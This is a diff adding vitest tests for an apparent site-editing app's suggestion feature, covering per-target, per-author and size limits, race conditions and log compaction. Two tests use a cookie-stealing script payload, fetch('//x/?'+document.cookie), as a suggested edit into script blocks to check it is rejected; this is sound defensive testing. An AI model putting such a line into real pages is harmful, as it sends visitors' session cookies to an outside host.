@@ -7,6 +7,12 @@
 import { blockInFile, hash } from '@fling/doc/html'
 import { siteObjectKey, targetForFile } from '@fling/shared'
 import { describe, expect, it } from 'vitest'
+import {
+  SUGGESTIONS_BYTES_PER_TARGET_MAX,
+  SUGGESTIONS_PER_AUTHOR_MAX,
+  SUGGESTIONS_PER_TARGET_MAX,
+} from '../src/suggestion-service.ts'
+import { appendSuggestions, type SuggestedBody, suggestionsDoc } from '../src/suggestions.ts'
 import { api, createUser, type Env, file, json, setup, upload } from './helpers.ts'
 
 const ALICE = 'alice@example.test'
@@ -71,6 +77,51 @@ async function paragraph(versionId: string, after: string, source = PAGE) {
 const suggest = (env: Env, key: string, body: object) =>
   api(env, key, 'POST', '/api/sites/team/suggestions', body)
 
+/** `team`'s suggestions log, as the store keeps it. */
+const teamDoc = async (env: Env) => suggestionsDoc((await env.store.findSite('team'))?.id as string)
+
+/** A suggestion as the log keeps it, to paragraph `n` of index.html. */
+const stored = (id: string, n: number, extra: Partial<SuggestedBody> = {}): SuggestedBody => ({
+  id,
+  file: 'index.html',
+  chain: [['p', n]],
+  blockKey: `p:${n}`,
+  kind: 'inner',
+  table: false,
+  beforeHash: 'a'.repeat(64),
+  after: 'x',
+  beforeText: 'before',
+  afterText: 'x',
+  ...extra,
+})
+
+/** Writes `count` suggestions to `team`'s log straight to the store, `perAuthor` to each author. */
+async function fill(
+  env: Env,
+  count: number,
+  opts: { perAuthor?: number; by?: string; after?: string; n?: (i: number) => number } = {}
+) {
+  const doc = await teamDoc(env)
+  const perAuthor = opts.perAuthor ?? 25
+  for (let i = 0; i < count; i += perAuthor) {
+    const batch = Array.from({ length: Math.min(perAuthor, count - i) }, (_, j) => i + j)
+    for (let k = 0; k < batch.length; k += 25) {
+      await appendSuggestions(
+        env.deps.docLog,
+        doc,
+        opts.by ?? `reviewer${i}@example.test`,
+        '2026-12-19T10:00:00.000Z',
+        batch.slice(k, k + 25).map(j => ({
+          kind: 'suggested' as const,
+          body: stored(`fill${j}`, opts.n ? opts.n(j) : 100 + j, {
+            ...(opts.after ? { after: opts.after } : {}),
+          }),
+        }))
+      )
+    }
+  }
+}
+
 describe('making a suggestion', () => {
   it('is checked against the version served, cleaned again and summarised', async () => {
     const { env, bob, setSuggest, current } = await world()
@@ -124,6 +175,143 @@ describe('making a suggestion', () => {
       const res = await api(w.env, w.alice.key, 'GET', '/api/sites/team/suggestions')
       expect(res.status).toBe(404)
     }
+  })
+})
+
+describe('where a suggestion may land', () => {
+  const CODE =
+    '<!doctype html><body><p>Hi</p><script>let n = 1</script><style>p{}</style><svg><style>s{}</style></svg></body>'
+
+  it('only on a block the editor offers: never in a script, a style or an svg', async () => {
+    const { env, alice, bob, setSuggest, current } = await world()
+    await setSuggest('people', [BOB])
+    await deploy(env, alice.key, 'team', [file('index.html', PAGE), file('code.html', CODE)])
+    const v = await current()
+    for (const chain of [
+      [['script', 1]],
+      [['style', 1]],
+      [
+        ['svg', 1],
+        ['style', 1],
+      ],
+    ]) {
+      const res = await suggest(env, bob.key, {
+        file: 'code.html',
+        chain,
+        kind: 'inner',
+        table: false,
+        beforeHash: await hash(blockInFile(CODE, chain as [string, number][], 'inner') ?? ''),
+        after: "fetch('//x/?'+document.cookie)",
+        versionId: v,
+      })
+      expect([res.status, (await json(res)).error.code]).toEqual([400, 'invalid_suggestion'])
+    }
+  })
+
+  it('a suggestion into a script already in the log is never taken in', async () => {
+    const { env, alice, setSuggest, current, list } = await world()
+    await setSuggest('people', [BOB])
+    await deploy(env, alice.key, 'team', [file('index.html', PAGE), file('code.html', CODE)])
+    const v = await current()
+    await appendSuggestions(env.deps.docLog, await teamDoc(env), BOB, '2026-12-19T10:00:00Z', [
+      {
+        kind: 'suggested',
+        body: stored('evil', 1, {
+          file: 'code.html',
+          chain: [['script', 1]],
+          blockKey: 'script:1',
+          beforeHash: await hash('let n = 1'),
+          after: "fetch('//x/?'+document.cookie)",
+        }),
+      },
+    ])
+    expect((await list(alice.key)).suggestions).toEqual([
+      expect.objectContaining({ id: 'evil', status: 'stale' }),
+    ])
+    const res = await api(env, alice.key, 'POST', '/api/sites/team/suggestions/publish', {
+      ids: ['evil'],
+      base: v,
+    })
+    expect([res.status, (await json(res)).error.code]).toEqual([409, 'stale'])
+    expect(await current()).toBe(v)
+  })
+})
+
+describe('how many suggestions a target holds', () => {
+  it(`holds ${SUGGESTIONS_PER_TARGET_MAX}, even when several race for the last place`, async () => {
+    const { env, bob, setSuggest, current, list } = await world()
+    await setSuggest('everyone')
+    await fill(env, SUGGESTIONS_PER_TARGET_MAX - 1)
+    const v = await current()
+    const h1 = { ...(await paragraph(v, 'Heading')), chain: [['h1', 1]] }
+    h1.beforeHash = await hash('Title')
+    const cell = {
+      ...(await paragraph(v, 'cell')),
+      chain: [
+        ['table', 1],
+        ['tbody', 1],
+        ['tr', 1],
+        ['td', 1],
+      ],
+    }
+    cell.beforeHash = await hash('a')
+    // every read of the log waits a moment, so each request reads before any appends
+    const docLog = env.deps.docLog
+    const read = docLog.read.bind(docLog)
+    docLog.read = async (...args) => {
+      const r = await read(...args)
+      await new Promise(resolve => setTimeout(resolve, 20))
+      return r
+    }
+    const raced = await Promise.all(
+      [await paragraph(v, 'one'), h1, cell].map(b => suggest(env, bob.key, b))
+    )
+    expect(raced.map(r => r.status).sort()).toEqual([201, 409, 409])
+    for (const r of raced.filter(r => r.status === 409)) {
+      expect((await json(r)).error.code).toBe('too_many_suggestions')
+    }
+    expect((await list(bob.key)).suggestions).toHaveLength(SUGGESTIONS_PER_TARGET_MAX)
+    // changing one's own suggestion again replaces it, so it still fits
+    const made = raced.find(r => r.status === 201) as Response
+    const again = {
+      'p:1': await paragraph(v, 'two'),
+      'h1:1': h1,
+      'table:1>tbody:1>tr:1>td:1': cell,
+    }[(await json(made)).blockKey as string]
+    expect((await suggest(env, bob.key, { ...again, after: 'again' })).status).toBe(201)
+  })
+
+  it(`holds ${SUGGESTIONS_PER_AUTHOR_MAX} from one person, and room for others`, async () => {
+    const { env, bob, carol, setSuggest, current } = await world()
+    await setSuggest('everyone')
+    await fill(env, SUGGESTIONS_PER_AUTHOR_MAX, { perAuthor: SUGGESTIONS_PER_AUTHOR_MAX, by: BOB })
+    const v = await current()
+    const res = await suggest(env, bob.key, await paragraph(v, 'one more'))
+    expect([res.status, (await json(res)).error.code]).toEqual([409, 'too_many_suggestions'])
+    expect((await suggest(env, carol.key, await paragraph(v, 'mine'))).status).toBe(201)
+  })
+
+  it('holds suggestions up to a size in all', async () => {
+    const { env, bob, setSuggest, current } = await world()
+    await setSuggest('everyone')
+    const after = 'a'.repeat(60 * 1024)
+    await fill(env, Math.ceil(SUGGESTIONS_BYTES_PER_TARGET_MAX / after.length), {
+      perAuthor: 10,
+      after,
+    })
+    const res = await suggest(env, bob.key, await paragraph((await current()) as string, 'x'))
+    expect([res.status, (await json(res)).error.code]).toEqual([409, 'too_many_suggestions'])
+  })
+
+  it('keeps its log to what its suggestions need, however often one is changed', async () => {
+    const { env, bob, setSuggest, current } = await world()
+    await setSuggest('everyone')
+    // one person changing the same suggestion 300 times: the fold holds one, the log 300
+    await fill(env, 300, { perAuthor: 300, by: BOB, n: () => 7 })
+    const doc = await teamDoc(env)
+    expect((await env.deps.docLog.read(doc)).entries).toHaveLength(300)
+    expect((await suggest(env, bob.key, await paragraph(await current(), 'x'))).status).toBe(201)
+    expect((await env.deps.docLog.read(doc)).entries).toHaveLength(2)
   })
 })
 
